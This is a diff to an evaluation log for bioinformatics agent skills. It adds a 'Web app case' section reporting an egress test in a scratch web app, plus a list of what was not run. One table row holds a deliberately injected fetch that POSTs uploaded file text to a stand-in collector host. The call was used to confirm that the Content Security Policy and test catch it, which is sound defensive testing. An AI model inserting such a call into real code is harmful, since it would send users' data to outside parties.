@@ -32,7 +32,7 @@ Three kinds of work were run end to end in scratch directories by subagents that
 | Rust tool | samtools flagstat port (noodles), reference samtools 1.21 by digest | Lines 1 to 8 byte-identical on 24 fixtures and a 4,096-flag sweep; differential test found single-precision percentages and a noodles `@HD VN:1` rejection. Lines 9 to 16, benchmark and thread checks not run |
 | Light path | pasilla Analysis then Figures | 7 questions and 22 files against about 25 and 51 for the full run, with the same result and caveat. It works only because `/bio-explore` keeps the controls |
 
-Across all seven kinds the agents put the overhead at roughly 5 to 8 times a direct build. The verification parts paid for themselves; the ceremony (glossary seed, labels, unaccepted ADR drafts, the setup interview) did not.
+Across all the earlier kinds (seven then in the set; Web app came later) the agents put the overhead at roughly 5 to 8 times a direct build. The verification parts paid for themselves; the ceremony (glossary seed, labels, unaccepted ADR drafts, the setup interview) did not.
 
 ## Third round: re-test of the light path and the Pipeline kind
 
@@ -41,6 +41,22 @@ Both re-tests, run by agents that had not seen the earlier output, found every e
 ## Fourth round: revised `bio-explore` and `bio-figure`
 
 A best-practice survey (rigorous analysis; clear figures) led to a rewrite of `bio-explore` (analysis plan before the first model, design stop rule, unit of replication, controls, robustness set, stability statement, `pre-specified` versus `confirmed`) and `bio-figure` (panel plan, render-view-fix loop with automated checks, chart-form table, venue profiles). Two re-tests, one full-path (pasilla) and one light-path (airway), showed clearly better rigour: negative controls with hit counts, intervals, a stated robustness range and no escalation of a fragile count with intact controls. Figures improved on checkable defects (capped axes, no legend over data, no label collisions, per-sample points and CIs), but the full-path figure had four panels and was too busy, so the skill now limits the main figure to three panels that carry the claim, with QC and robustness in a supplement and gene symbols instead of numbered references. `figqc.py` no longer flags leader-line labels as overlaps, reports skipped dense layers and flags text overhanging an axes. Light mode now still does sample QC and diagnostics, and the six-line plan became seven lines that include the robustness set.
+
+## Web app case, 5 Nov 2026
+
+This is a mechanical check of the scaffold that `bio-webapp` describes, not a simulated agent run through `/bio-grill`, `/bio-spec`, `/bio-tickets` and `/bio-implement`. That end-to-end run was not done, so nothing here shows that an agent following the skills produces such a scaffold. What it does show is that the egress test in a scaffold of that shape passes when clean and fails when a third-party request is added.
+
+What ran, in a copy of the scratch app (Vite, React, TypeScript, Playwright; Chromium; policy `default-src 'self'; connect-src 'self'; img-src 'self' data:`), using only the egress test (`npx playwright test tests/app.spec.ts -g "no egress"`) after `npm run build`:
+
+| Case | Change | Result |
+| --- | --- | --- |
+| Clean, CSP present | none | Pass (1 test, about 1.6 s) |
+| Third-party request, CSP present | `fetch("https://collector.example.invalid/upload", { method: "POST", body: text })` added to the file handler | Fail. No `request` event; two console messages, one naming `connect-src 'self'` and one saying the fetch was refused by the Content Security Policy |
+| Third-party request, CSP relaxed to `default-src * data: 'unsafe-inline'` | same fetch | Fail. Two `request`/`requestfailed` events for `https://collector.example.invalid/upload` |
+
+The `.invalid` host cannot resolve, and the body was a toy fixture. The original scratch app was not edited.
+
+Not run: the other Vitest and Playwright tests in the scratch app; the offline check (`setOffline`) and the visible privacy statement assertion, which this scratch test does not contain (the page has the statement, but this test does not assert it); the case with the CSP wholly absent rather than relaxed; the Pages workflow itself; any run of the skills by an agent or a person.
 
 ## Fixes applied (text changes to the skills)
 
